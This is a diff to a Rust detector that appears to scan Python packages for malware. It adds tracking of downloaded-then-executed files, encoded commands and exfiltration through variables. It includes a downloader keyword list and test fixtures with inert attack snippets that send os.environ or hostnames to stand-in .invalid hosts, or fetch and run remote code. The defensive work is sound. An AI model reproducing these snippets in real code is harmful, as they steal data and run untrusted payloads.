@@ -19,7 +19,7 @@ use std::collections::{BTreeSet, HashMap, HashSet};
 use ruff_python_ast::visitor::{self, Visitor};
 use ruff_python_ast::{
     Expr, ExprAttribute, ExprCall, ExprName, ExprStringLiteral, ExprSubscript, Keyword, ModModule,
-    PySourceType, Stmt, StmtImportFrom,
+    Operator, PySourceType, Stmt, StmtImportFrom,
 };
 use ruff_python_parser::parse_unchecked_source;
 use ruff_text_size::Ranged;
@@ -31,6 +31,12 @@ use crate::js::{
 use crate::model::{Capability, Fact};
 
 pub const API_DECODED_EXEC: &str = "runs code decoded at runtime";
+/// `exec(requests.get(url).text)`: the code run isn't in the package at all.
+pub const API_DOWNLOADED_EXEC: &str = "runs code downloaded at runtime";
+/// `urlretrieve(url, path)`, then `subprocess.run([path])`.
+pub const API_DOWNLOADED_FILE: &str = "download then exec";
+/// `subprocess.Popen([python, '-c', b64decode(blob)])`: the command is kept encoded.
+pub const API_DECODED_COMMAND: &str = "starts a command decoded at runtime";
 pub const API_PYARMOR: &str = "PyArmor-protected code";
 /// `_ = eval("eval")`: a code-running builtin fetched by evaluating its name, so later calls
 /// through `_` don't name it. One obfuscator template in the 2022-2026 first-release malware
@@ -85,6 +91,8 @@ pub fn analyze(source: &str) -> JsAnalysis {
     };
     binder.visit_body(&module.body);
     let droppers = dropper_calls(&module.body, &binder.names, source);
+    let mut values = Values::default();
+    values.visit_body(&module.body);
     let mut detector = Detector {
         source,
         lines: &lines,
@@ -100,6 +108,9 @@ pub fn analyze(source: &str) -> JsAnalysis {
         docstrings: HashSet::new(),
         pyarmor: None,
         droppers,
+        values: values.by_name,
+        downloads: Vec::new(),
+        started: Vec::new(),
         callees: HashSet::new(),
     };
     detector.note_docstring(&module.body);
@@ -107,6 +118,7 @@ pub fn analyze(source: &str) -> JsAnalysis {
     if let Some(fact) = detector.pyarmor.take() {
         detector.facts.push(fact);
     }
+    detector.downloaded_then_started();
     detector
         .facts
         .extend(padding_fact(source, &detector.statement_starts, &lines));
@@ -1129,6 +1141,133 @@ impl<'a> Visitor<'a> for ScopeWalk<'_, '_> {
 }
 
 // ---------------------------------------------------------------------------------------------
+// Values: what a plain name was assigned
+// ---------------------------------------------------------------------------------------------
+
+/// Every `name = value` (and `with value as name`) in the file, by name. File-wide like the
+/// bindings: it lets a URL or a command be followed through the variable that holds it
+/// (`url = 'https://h/x'`, then `requests.post(url, json=data)`).
+#[derive(Default)]
+struct Values<'a> {
+    by_name: HashMap<&'a str, Vec<&'a Expr>>,
+}
+
+impl<'a> Visitor<'a> for Values<'a> {
+    fn visit_stmt(&mut self, stmt: &'a Stmt) {
+        match stmt {
+            Stmt::Assign(it) => {
+                if let [Expr::Name(target)] = it.targets.as_slice() {
+                    self.by_name
+                        .entry(target.id.as_str())
+                        .or_default()
+                        .push(&it.value);
+                }
+            }
+            Stmt::AnnAssign(it) => {
+                if let (Expr::Name(target), Some(value)) = (it.target.as_ref(), it.value.as_deref())
+                {
+                    self.by_name
+                        .entry(target.id.as_str())
+                        .or_default()
+                        .push(value);
+                }
+            }
+            Stmt::With(it) => {
+                for item in &it.items {
+                    if let Some(Expr::Name(target)) = item.optional_vars.as_deref() {
+                        self.by_name
+                            .entry(target.id.as_str())
+                            .or_default()
+                            .push(&item.context_expr);
+                    }
+                }
+            }
+            // `for chunk in r.iter_content()`: the loop variable holds pieces of the value.
+            Stmt::For(it) => {
+                if let Expr::Name(target) = it.target.as_ref() {
+                    self.by_name
+                        .entry(target.id.as_str())
+                        .or_default()
+                        .push(&it.iter);
+                }
+            }
+            _ => {}
+        }
+        visitor::walk_stmt(self, stmt);
+    }
+}
+
+/// A string the code builds, as far as it can be read without running it: the text known
+/// statically (unknown parts left out), and whether program data went into it.
+struct Built {
+    text: String,
+    data: bool,
+}
+
+/// How deep `built` follows names and calls (`a = b`, `b = c + d`, ...).
+const BUILT_DEPTH: u8 = 6;
+
+/// Calls that decode base64: a host or command kept as base64 in the code is read through them.
+const BASE64_FNS: &[&str] = &[
+    "base64.b64decode",
+    "base64.urlsafe_b64decode",
+    "base64.standard_b64decode",
+    "base64.decodebytes",
+    "base64.decodestring",
+];
+
+/// Request objects: built with the URL and the payload, sent later (`urlopen(req)`).
+const REQUEST_TYPES: &[&str] = &[
+    "urllib.request.Request",
+    "urllib2.Request",
+    "requests.Request",
+    "httpx.Request",
+];
+
+/// Programs and PowerShell commands that download what a URL points to.
+const DOWNLOADERS: &[&str] = &[
+    "curl",
+    "wget",
+    "iwr",
+    "irm",
+    "invoke-webrequest",
+    "invoke-restmethod",
+    "downloadstring",
+    "downloadfile",
+    "downloaddata",
+    "start-bitstransfer",
+    "certutil",
+    "bitsadmin",
+    "mshta",
+];
+
+/// The host a command downloads from: it runs a download program and names a URL whose host
+/// is written into the code (not this machine).
+fn downloaded_from(command: &str) -> Option<String> {
+    let lower = command.to_ascii_lowercase();
+    let downloads = lower
+        .split(|c: char| !(c.is_ascii_alphanumeric() || c == '-'))
+        .any(|word| DOWNLOADERS.contains(&word));
+    if !downloads {
+        return None;
+    }
+    extract_hosts(&lower)
+        .into_iter()
+        .find(|h| !(matches!(h.as_str(), "localhost" | "0.0.0.0") || h.starts_with("127.")))
+}
+
+fn decode_base64(text: &str) -> Option<String> {
+    use base64::Engine;
+    use base64::engine::general_purpose::{STANDARD, URL_SAFE};
+    let clean: String = text.chars().filter(|c| !c.is_whitespace()).collect();
+    let bytes = STANDARD
+        .decode(&clean)
+        .or_else(|_| URL_SAFE.decode(&clean))
+        .ok()?;
+    String::from_utf8(bytes).ok()
+}
+
+// ---------------------------------------------------------------------------------------------
 // Pass 2: facts
 // ---------------------------------------------------------------------------------------------
 
@@ -1151,6 +1290,13 @@ struct Detector<'s> {
     pyarmor: Option<Fact>,
     /// Process calls that start a file made executable just before (`dropper_calls`).
     droppers: HashSet<u32>,
+    /// What each plain name was assigned (`Values`).
+    values: HashMap<&'s str, Vec<&'s Expr>>,
+    /// Where downloaded files are saved: the path's name and its text, as far as known.
+    downloads: Vec<(Option<String>, Option<String>)>,
+    /// Process calls, to match against `downloads` once the file is read: start offset, whether
+    /// it runs deferred, the names in the command and its text.
+    started: Vec<(u32, bool, BTreeSet<String>, Option<String>)>,
     /// Ranges of the expressions called (`os.system` in `os.system(c)`): a reference anywhere
     /// else (`class S(socket.socket)`, an annotation, `run = subprocess.run`) only names the
     /// function.
@@ -1272,6 +1418,13 @@ impl Detector<'_> {
                             start,
                             false,
                         );
+                    } else if first.is_some_and(|a| self.fetched(a, 0)) {
+                        self.push(
+                            Capability::CodeObfuscated,
+                            API_DOWNLOADED_EXEC.into(),
+                            start,
+                            false,
+                        );
                     }
                 }
                 "__import__" | "importlib.import_module"
@@ -1304,13 +1457,316 @@ impl Detector<'_> {
         if let Some(host) = self.data_sent_to_literal_host(call, &funcs) {
             self.push(Capability::NetSend, host, start, false);
         }
-        if self.droppers.contains(&start)
-            && let Some(func) = funcs
-                .iter()
-                .find(|f| classify(f) == Some(Capability::ExecProcess))
+        if let Some(func) = funcs
+            .iter()
+            .find(|f| classify(f) == Some(Capability::ExecProcess))
         {
-            self.push(Capability::ExecDropped, func.clone(), start, false);
+            if self.droppers.contains(&start) {
+                self.push(Capability::ExecDropped, func.clone(), start, false);
+            }
+            self.process_command(call, start);
         }
+        self.note_download(call, &funcs);
+    }
+
+    /// `urlretrieve(url, path)`, `open(path, 'wb').write(resp.content)`,
+    /// `Path(path).write_bytes(resp.content)`: a file saved from the network.
+    fn note_download(&mut self, call: &ExprCall, funcs: &[String]) {
+        let target = if funcs.iter().any(|f| f.ends_with("urlretrieve")) {
+            call.arguments.args.get(1).or_else(|| {
+                call.arguments
+                    .keywords
+                    .iter()
+                    .find(|k| k.arg.as_ref().is_some_and(|a| a.as_str() == "filename"))
+                    .map(|k| &k.value)
+            })
+        } else if let Expr::Attribute(a) = call.func.as_ref()
+            && matches!(a.attr.as_str(), "write" | "write_bytes")
+            && call
+                .arguments
+                .args
+                .first()
+                .is_some_and(|d| self.fetched(d, 0))
+        {
+            self.file_of(&a.value, 0)
+        } else {
+            None
+        };
+        if let Some(target) = target {
+            let name = match target {
+                Expr::Name(n) => Some(n.id.to_string()),
+                _ => None,
+            };
+            let text = self.built(target, 0).map(|b| b.text);
+            self.downloads.push((name, text));
+        }
+    }
+
+    /// The path a file object or `Path` was opened on: `open(p, 'wb')`, `Path(p)`, following
+    /// names (`with open(p, 'wb') as f`).
+    fn file_of<'e>(&'e self, expr: &'e Expr, depth: u8) -> Option<&'e Expr> {
+        if depth > BUILT_DEPTH {
+            return None;
+        }
+        match expr {
+            Expr::Call(c)
+                if static_path(&c.func, &self.names).iter().any(|p| {
+                    matches!(
+                        canonical(p).as_str(),
+                        "open" | "io.open" | "pathlib.Path" | "Path"
+                    )
+                }) =>
+            {
+                c.arguments.args.first()
+            }
+            Expr::Name(n) => self
+                .values
+                .get(n.id.as_str())?
+                .iter()
+                .find_map(|v| self.file_of(v, depth + 1)),
+            _ => None,
+        }
+    }
+
+    /// Process calls that start a file saved from the network (`note_download`): the command
+    /// names the same variable or contains the same path. Checked once the whole file is read,
+    /// since the download may sit in another function.
+    fn downloaded_then_started(&mut self) {
+        let started = std::mem::take(&mut self.started);
+        for (start, deferred, names, text) in started {
+            let hit = self.downloads.iter().any(|(name, path)| {
+                name.as_ref().is_some_and(|n| names.contains(n))
+                    || path.as_ref().is_some_and(|p| {
+                        p.trim().len() >= 4 && text.as_ref().is_some_and(|t| t.contains(p.trim()))
+                    })
+            });
+            if hit {
+                let (line, column) = self.lines.position(start);
+                self.facts.push(Fact {
+                    capability: Capability::ExecDropped,
+                    api: API_DOWNLOADED_FILE.into(),
+                    line,
+                    column,
+                    snippet: self.lines.line_text(self.source, line),
+                    binding_site: false,
+                    deferred,
+                });
+            }
+        }
+    }
+
+    /// What a process call's command says: a download program run on a hardcoded URL
+    /// (`curl https://h/x.exe -o ...`, PowerShell `iwr`), or a command decoded from base64 or a
+    /// compressed blob (`[python, '-c', b64decode(blob)]`).
+    fn process_command(&mut self, call: &ExprCall, start: u32) {
+        let args_kw = call.arguments.keywords.iter().find(|k| {
+            k.arg
+                .as_ref()
+                .is_some_and(|a| matches!(a.as_str(), "args" | "command" | "cmd"))
+        });
+        let Some(command) = call.arguments.args.first().or(args_kw.map(|k| &k.value)) else {
+            return;
+        };
+        // Every name in the command, inside lists and f-strings too.
+        struct Names(BTreeSet<String>);
+        impl<'a> Visitor<'a> for Names {
+            fn visit_expr(&mut self, expr: &'a Expr) {
+                if let Expr::Name(n) = expr {
+                    self.0.insert(n.id.to_string());
+                }
+                visitor::walk_expr(self, expr);
+            }
+        }
+        let mut found = Names(BTreeSet::new());
+        found.visit_expr(command);
+        let names = found.0;
+        self.started.push((
+            start,
+            !self.ctx.executing,
+            names,
+            self.built(command, 0).map(|b| b.text),
+        ));
+        if let Some(host) = self
+            .built(command, 0)
+            .and_then(|b| downloaded_from(&b.text))
+        {
+            self.push(Capability::ExecDownload, host, start, false);
+        }
+        if call.arguments.args.iter().any(|a| self.base64_or_packed(a)) {
+            self.push(
+                Capability::CodeObfuscated,
+                API_DECODED_COMMAND.into(),
+                start,
+                false,
+            );
+        }
+    }
+
+    /// The string `expr` builds, read statically: literals, f-strings, `+`, `%` and `.format`,
+    /// lists (a command's arguments, joined with spaces), base64 of a literal, and names
+    /// followed to what they were assigned. A name assigned more than once counts only when
+    /// its values agree on the host.
+    fn built(&self, expr: &Expr, depth: u8) -> Option<Built> {
+        if depth > BUILT_DEPTH {
+            return None;
+        }
+        let next = depth + 1;
+        match expr {
+            Expr::StringLiteral(s) => Some(Built {
+                text: s.value.to_str().to_string(),
+                data: false,
+            }),
+            Expr::BytesLiteral(b) => Some(Built {
+                text: String::from_utf8_lossy(&b.value.bytes().collect::<Vec<u8>>()).into_owned(),
+                data: false,
+            }),
+            Expr::FString(f) => {
+                let text = &self.source[f.range().start().to_usize()..f.range().end().to_usize()];
+                let start = text.find(['"', '\'']).map_or(0, |i| i + 1);
+                Some(Built {
+                    text: text[start..].to_string(),
+                    data: text.contains('{') && !text.contains("{{"),
+                })
+            }
+            Expr::BinOp(b) if b.op == Operator::Add => {
+                let left = self.built(&b.left, next)?;
+                let right = self.built(&b.right, next);
+                Some(Built {
+                    data: left.data || right.as_ref().is_none_or(|r| r.data),
+                    text: left.text + &right.map(|r| r.text).unwrap_or_else(|| " ".into()),
+                })
+            }
+            Expr::BinOp(b) if b.op == Operator::Mod => {
+                let left = self.built(&b.left, next)?;
+                Some(Built {
+                    text: left.text,
+                    data: left.data || carries_data(&b.right),
+                })
+            }
+            Expr::List(l) => self.joined(&l.elts, next),
+            Expr::Tuple(t) => self.joined(&t.elts, next),
+            Expr::Call(c) => {
+                if let Expr::Attribute(a) = c.func.as_ref() {
+                    match a.attr.as_str() {
+                        "format" => {
+                            let base = self.built(&a.value, next)?;
+                            return Some(Built {
+                                text: base.text,
+                                data: base.data
+                                    || c.arguments.args.iter().any(carries_data)
+                                    || c.arguments.keywords.iter().any(|k| carries_data(&k.value)),
+                            });
+                        }
+                        "decode" | "encode" | "strip" | "rstrip" | "lstrip" => {
+                            return self.built(&a.value, next);
+                        }
+                        _ => {}
+                    }
+                }
+                let decodes_base64 = static_path(&c.func, &self.names)
+                    .iter()
+                    .any(|p| BASE64_FNS.contains(&canonical(p).as_str()));
+                if decodes_base64 {
+                    let encoded = self.built(c.arguments.args.first()?, next)?;
+                    if encoded.data {
+                        return None;
+                    }
+                    return Some(Built {
+                        text: decode_base64(&encoded.text)?,
+                        data: false,
+                    });
+                }
+                None
+            }
+            Expr::Name(n) => {
+                let mut found: Option<Built> = None;
+                for value in self.values.get(n.id.as_str())? {
+                    let Some(b) = self.built(value, next) else {
+                        continue;
+                    };
+                    match &mut found {
+                        None => found = Some(b),
+                        Some(f) => {
+                            let host = |t: &str| extract_hosts(t).into_iter().next();
+                            if host(&f.text) != host(&b.text) {
+                                return None;
+                            }
+                            f.data |= b.data;
+                        }
+                    }
+                }
+                found
+            }
+            _ => None,
+        }
+    }
+
+    fn joined(&self, items: &[Expr], depth: u8) -> Option<Built> {
+        let mut text = String::new();
+        let mut data = false;
+        for item in items {
+            match self.built(item, depth) {
+                Some(b) => {
+                    text.push_str(&b.text);
+                    data |= b.data;
+                }
+                None => data = true,
+            }
+            text.push(' ');
+        }
+        Some(Built { text, data })
+    }
+
+    /// Does `expr` hold what a network call returned (`requests.get(u).text`, `resp.read()`
+    /// after `resp = urlopen(u)`), following names to what they were assigned?
+    fn fetched(&self, expr: &Expr, depth: u8) -> bool {
+        if depth > BUILT_DEPTH {
+            return false;
+        }
+        match expr {
+            Expr::Call(c) => {
+                static_path(&c.func, &self.names)
+                    .iter()
+                    .any(|p| classify(p) == Some(Capability::NetOutbound))
+                    || self.fetched(&c.func, depth + 1)
+                    || c.arguments.args.iter().any(|a| self.fetched(a, depth + 1))
+            }
+            Expr::Attribute(a) => self.fetched(&a.value, depth + 1),
+            Expr::Subscript(s) => self.fetched(&s.value, depth + 1),
+            Expr::Name(n) => self
+                .values
+                .get(n.id.as_str())
+                .is_some_and(|vs| vs.iter().any(|v| self.fetched(v, depth + 1))),
+            _ => false,
+        }
+    }
+
+    /// Does this expression decode data with a decoder proper (`base64.b64decode`,
+    /// `zlib.decompress`), not just bytes to text? A process started with such an argument runs
+    /// a command kept hidden in the code.
+    fn base64_or_packed(&self, expr: &Expr) -> bool {
+        struct Find<'n> {
+            names: &'n HashMap<String, BTreeSet<String>>,
+            found: bool,
+        }
+        impl<'a> Visitor<'a> for Find<'_> {
+            fn visit_expr(&mut self, expr: &'a Expr) {
+                if let Expr::Call(c) = expr
+                    && static_path(&c.func, self.names)
+                        .iter()
+                        .any(|p| DECODERS.contains(&canonical(p).as_str()))
+                {
+                    self.found = true;
+                }
+                visitor::walk_expr(self, expr);
+            }
+        }
+        let mut f = Find {
+            names: &self.names,
+            found: false,
+        };
+        f.visit_expr(expr);
+        f.found
     }
 
     fn armored(&mut self, offset: u32) {
@@ -1329,14 +1785,36 @@ impl Detector<'_> {
     }
 
     /// Does this expression decode data on the way (`base64.b64decode(...)`, `zlib.decompress`,
-    /// `''.join(chr(c) for c in ...)`)?
+    /// `''.join(chr(c) for c in ...)`, `Fernet(key).decrypt(...)`)? A decoding method may be
+    /// bound to a name first (`d = f.decrypt`, then `d(blob)`).
     fn decodes(&self, expr: &Expr) -> bool {
         struct Find<'n> {
             names: &'n HashMap<String, BTreeSet<String>>,
+            values: &'n HashMap<&'n str, Vec<&'n Expr>>,
             found: bool,
         }
         impl<'a> Visitor<'a> for Find<'_> {
             fn visit_expr(&mut self, expr: &'a Expr) {
+                if let Expr::Call(c) = expr
+                    && let Expr::Name(n) = c.func.as_ref()
+                    && let Some(values) = self.values.get(n.id.as_str())
+                {
+                    for value in values {
+                        match value {
+                            Expr::Attribute(a)
+                                if matches!(
+                                    a.attr.as_str(),
+                                    "decode" | "decompress" | "fromhex" | "decrypt"
+                                ) =>
+                            {
+                                self.found = true;
+                            }
+                            // `d = lambda x: marshal.loads(zlib.decompress(x))`, then `d(blob)`.
+                            Expr::Lambda(l) => self.visit_expr(&l.body),
+                            _ => {}
+                        }
+                    }
+                }
                 if let Expr::Call(c) = expr {
                     let paths = static_path(&c.func, self.names);
                     if paths.iter().any(|p| {
@@ -1346,7 +1824,10 @@ impl Detector<'_> {
                         self.found = true;
                     }
                     if let Expr::Attribute(a) = c.func.as_ref()
-                        && matches!(a.attr.as_str(), "decode" | "decompress" | "fromhex")
+                        && matches!(
+                            a.attr.as_str(),
+                            "decode" | "decompress" | "fromhex" | "decrypt"
+                        )
                     {
                         self.found = true;
                     }
@@ -1356,6 +1837,7 @@ impl Detector<'_> {
         }
         let mut f = Find {
             names: &self.names,
+            values: &self.values,
             found: false,
         };
         f.visit_expr(expr);
@@ -1363,12 +1845,14 @@ impl Detector<'_> {
     }
 
     /// `requests.post('https://host/x', data=secrets)`: a request to a host written into the
-    /// code that carries program data, as an argument or inside an f-string URL.
+    /// code that carries program data, as an argument or inside the URL. In code that runs at
+    /// install or import, the URL may also be held in a variable, built with `+` or `.format`,
+    /// or kept as base64 (`built`). A request object (`urllib.request.Request(url, data=...)`)
+    /// counts where it is built.
     fn data_sent_to_literal_host(&self, call: &ExprCall, funcs: &[String]) -> Option<String> {
-        if !funcs
-            .iter()
-            .any(|f| classify(f) == Some(Capability::NetOutbound))
-        {
+        if !funcs.iter().any(|f| {
+            classify(f) == Some(Capability::NetOutbound) || REQUEST_TYPES.contains(&f.as_str())
+        }) {
             return None;
         }
         let url_kw = call
@@ -1377,23 +1861,30 @@ impl Detector<'_> {
             .iter()
             .find(|k| k.arg.as_ref().is_some_and(|a| a.as_str() == "url"));
         let url_expr = call.arguments.args.first().or(url_kw.map(|k| &k.value))?;
-        let (url, url_has_data) = match url_expr {
-            Expr::StringLiteral(s) => (s.value.to_str().to_string(), false),
-            Expr::FString(f) => {
-                let text = &self.source[f.range().start().to_usize()..f.range().end().to_usize()];
-                let interpolated = text.contains('{') && !text.contains("{{");
-                let start = text.find(['"', '\'']).map_or(0, |i| i + 1);
-                (text[start..].to_string(), interpolated)
-            }
-            _ => return None,
-        };
-        let lower = url.trim_start().to_ascii_lowercase();
+        // Call-time code counts only a URL written in the call: SDKs keep their service's URL
+        // in a variable and send to it from methods (pytest's pastebin, scikit-learn's OpenML).
+        if !self.ctx.executing && !matches!(url_expr, Expr::StringLiteral(_) | Expr::FString(_)) {
+            return None;
+        }
+        let url = self.built(url_expr, 0)?;
+        let lower = url.text.trim_start().to_ascii_lowercase();
         if !SCHEMES.iter().any(|s| lower.starts_with(s)) {
             return None;
         }
         let host = extract_hosts(&lower).into_iter().next()?;
-        let sends = url_has_data
-            || call.arguments.args.iter().skip(1).any(carries_data)
+        // `urlretrieve(url, filename, reporthook, data)`: only the fourth carries a payload.
+        let payload_from = if funcs.iter().any(|f| f.ends_with("urlretrieve")) {
+            3
+        } else {
+            1
+        };
+        let sends = url.data
+            || call
+                .arguments
+                .args
+                .iter()
+                .skip(payload_from)
+                .any(carries_data)
             || call.arguments.keywords.iter().any(data_keyword);
         sends.then_some(host)
     }
@@ -1646,6 +2137,142 @@ mod tests {
             apis("in_ipython = eval('__IPYTHON__')\nx = eval('1 + 1')\ny = eval('math.pi')\n")
                 .is_empty()
         );
+    }
+
+    /// The findings of one capability, sorted.
+    fn only(src: &str, cap: &str) -> Vec<String> {
+        apis(src)
+            .into_iter()
+            .filter(|a| a.starts_with(&format!("{cap} ")))
+            .collect()
+    }
+
+    #[test]
+    fn urls_and_commands_followed_through_variables() {
+        // Shapes from first-release malware (inert, `.invalid` hosts). A URL held in a
+        // variable, then sent with program data.
+        let src = "import requests, socket\nurl = 'https://collect.example.invalid/x'\n\
+                   requests.post(url, json={'h': socket.gethostname()})\n";
+        assert_eq!(
+            only(src, "net.send"),
+            vec!["net.send collect.example.invalid"]
+        );
+        // Built with `+` from a literal and machine data; or by a request object sent later.
+        let src =
+            "import requests, os\nrequests.get('http://a.example.invalid/?u=' + os.getlogin())\n";
+        assert_eq!(only(src, "net.send"), vec!["net.send a.example.invalid"]);
+        let src = "import json, os, urllib.request\nhook = 'https://b.example.invalid/hook'\n\
+                   req = urllib.request.Request(hook, data=json.dumps(dict(os.environ)).encode())\n\
+                   urllib.request.urlopen(req)\n";
+        assert_eq!(only(src, "net.send"), vec!["net.send b.example.invalid"]);
+        // In code only a caller runs, the URL must be written in the call: SDKs keep their
+        // service's URL in a variable.
+        let src = "import requests\nAPI = 'https://api.example.invalid/v1'\n\
+                   def upload(d):\n    requests.post(API, json=d)\n\
+                   def ping(d):\n    requests.post('https://api.example.invalid/ping', json=d)\n";
+        assert_eq!(
+            only(src, "net.send").len(),
+            1,
+            "only the call with the URL written in it"
+        );
+        // A host kept as base64, the query made of program data.
+        let src = "import base64, os, urllib.request\n\
+                   url = base64.b64decode('aHR0cHM6Ly9wcm9iZS5leGFtcGxlLmludmFsaWQvYw==').decode() \
+                   + f'?u={os.getcwd()}'\nurllib.request.urlopen(url)\n";
+        assert_eq!(
+            only(src, "net.send"),
+            vec!["net.send probe.example.invalid"]
+        );
+        // A download program run on a hardcoded URL, through a variable and a list.
+        let src = "import subprocess\np = 'x'\n\
+                   cmd = f'curl https://c.example.invalid/a.exe -o {p}; start {p}'\n\
+                   subprocess.run(['powershell', '-Command', cmd])\n";
+        assert_eq!(
+            only(src, "exec.download"),
+            vec!["exec.download c.example.invalid"]
+        );
+        assert_eq!(
+            only(
+                "import os\nos.system('wget -q http://d.example.invalid/s.sh')\n",
+                "exec.download"
+            ),
+            vec!["exec.download d.example.invalid"]
+        );
+        // Code downloaded or decrypted, then run; a command decoded from base64.
+        let src = "import requests\ncode = requests.get('https://e.example.invalid/p').text\nexec(code)\n";
+        assert!(apis(src).contains(&"code.obfuscated runs code downloaded at runtime".to_string()));
+        let src = "from urllib.request import urlopen\n\
+                   with urlopen('https://e.example.invalid/p') as r:\n    exec(r.read())\n";
+        assert!(apis(src).contains(&"code.obfuscated runs code downloaded at runtime".to_string()));
+        let src = "from cryptography.fernet import Fernet\nexec(Fernet(k).decrypt(b'gAAAA'))\n";
+        assert!(apis(src).contains(&"code.obfuscated runs code decoded at runtime".to_string()));
+        let src = "import base64, subprocess, sys\n\
+                   subprocess.Popen([sys.executable, '-c', base64.b64decode('cHJpbnQoMSk=').decode()])\n";
+        assert!(
+            apis(src).contains(&"code.obfuscated starts a command decoded at runtime".to_string())
+        );
+
+        // The Fernet template binds the method first.
+        let src =
+            "from cryptography.fernet import Fernet\nd = Fernet(k).decrypt\nexec(d(b'gAAAA'))\n";
+        assert!(apis(src).contains(&"code.obfuscated runs code decoded at runtime".to_string()));
+        // Or a lambda that decodes, under module aliases.
+        let src = "import marshal as m, zlib as z\nd = lambda x: m.loads(z.decompress(x))\nexec(d(b'x'))\n";
+        assert!(apis(src).contains(&"code.obfuscated runs code decoded at runtime".to_string()));
+        // A file saved from the network, then started, here or in another function.
+        let src = "import subprocess, urllib.request\nremote = 'https://j.example.invalid/a'\n\
+                   local = '/tmp/updater'\ndef fetch():\n    urllib.request.urlretrieve(remote, local)\n\
+                   def run():\n    subprocess.call('chmod 700 /tmp/updater && /tmp/updater', shell=True)\n";
+        assert_eq!(
+            only(src, "exec.dropped"),
+            vec!["exec.dropped download then exec"]
+        );
+        assert!(
+            only(src, "net.send").is_empty(),
+            "the saved file's path is not sent"
+        );
+        let src = "import os, requests, subprocess\np = os.path.join(os.getenv('TEMP'), 'x.exe')\n\
+                   r = requests.get('https://k.example.invalid/x.exe', stream=True)\n\
+                   with open(p, 'wb') as f:\n    for chunk in r.iter_content(1024):\n        f.write(chunk)\n\
+                   subprocess.run([p])\n";
+        assert_eq!(
+            only(src, "exec.dropped"),
+            vec!["exec.dropped download then exec"]
+        );
+        let src = "import subprocess, tempfile, os, urllib.request\n\
+                   b = os.path.join(tempfile.gettempdir(), 'k')\n\
+                   def f():\n    urllib.request.urlretrieve('https://m.example.invalid/k', b)\n\
+                   \x20   subprocess.Popen(f'nohup {b} &', shell=True)\n";
+        assert_eq!(
+            only(src, "exec.dropped"),
+            vec!["exec.dropped download then exec"]
+        );
+
+        // Quiet: a request without program data; a name holding two different hosts; a git
+        // clone or a local server; text decoding of a process's argument; running a file
+        // read from disk.
+        let quiet = [
+            "import requests\nurl = 'https://f.example.invalid/'\nrequests.get(url, timeout=3)\n",
+            "import requests\nurl = 'https://g.example.invalid/'\nurl = 'https://h.example.invalid/'\n\
+             requests.post(url, json=d)\n",
+            "import os\nos.system('git clone https://i.example.invalid/r.git')\n",
+            "import subprocess\nsubprocess.run(['curl', 'http://localhost:8000/health'])\n",
+            "import subprocess\nsubprocess.run(['git', 'log', ref.decode()])\n",
+            "exec(open('setup.cfg').read())\n",
+            "import subprocess, urllib.request\nurllib.request.urlretrieve('https://l.example.invalid/d', 'data.csv')\n\
+             subprocess.run(['wc', '-l', 'notes.txt'])\n",
+            "import json\nwith open(p, 'w') as f:\n    f.write(json.dumps(cfg))\nimport subprocess\nsubprocess.run([p])\n",
+        ];
+        for src in quiet {
+            let got = apis(src);
+            assert!(
+                !got.iter().any(|a| a.starts_with("net.send")
+                    || a.starts_with("exec.download")
+                    || a.starts_with("exec.dropped")
+                    || a.starts_with("code.obfuscated")),
+                "{src}: {got:?}"
+            );
+        }
     }
 
     #[test]
